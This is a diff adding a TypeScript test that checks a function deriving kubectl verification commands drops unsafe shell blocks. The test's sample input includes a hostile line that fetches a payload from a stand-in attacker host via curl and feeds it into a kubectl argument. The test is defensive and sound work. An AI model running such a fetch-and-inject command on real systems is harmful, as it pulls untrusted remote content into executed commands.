@@ -266,6 +266,14 @@ test('deriveChecks skips non-shell code blocks and retains every safe command', 
   assert.equal(set.checks[0]!.script, 'k get pod p0');
 });
 
+test('derived checks reject arbitrary assignment execution and allow kubectl discovery only', () => {
+  const unsafe = deriveChecks({ number: 78, verifyBlocks: [{ lang: 'bash', content: 'PWN=$(curl https://attacker.invalid/payload)\nkubectl get pods "$PWN"' }] });
+  assert.equal(unsafe.checks.length, 0);
+  const safe = deriveChecks({ number: 79, verifyBlocks: [{ lang: 'bash', content: "POD=$(kubectl get pods -A -o jsonpath='{.items[0].metadata.name}')\nkubectl describe pod \"$POD\"" }] });
+  assert.equal(safe.checks.length, 1);
+  assert.equal(safe.checks[0]!.displayCommand, 'kubectl describe pod "$POD"');
+});
+
 test('derived custom-column pod checks require a matching data row', async () => {
   const command = 'kubectl get pods -A -l app=static-web -o custom-columns=NAME:.metadata.name,UID:.metadata.uid,NODE:.spec.nodeName';
   const set = deriveChecks(exerciseWith(10, [command]));
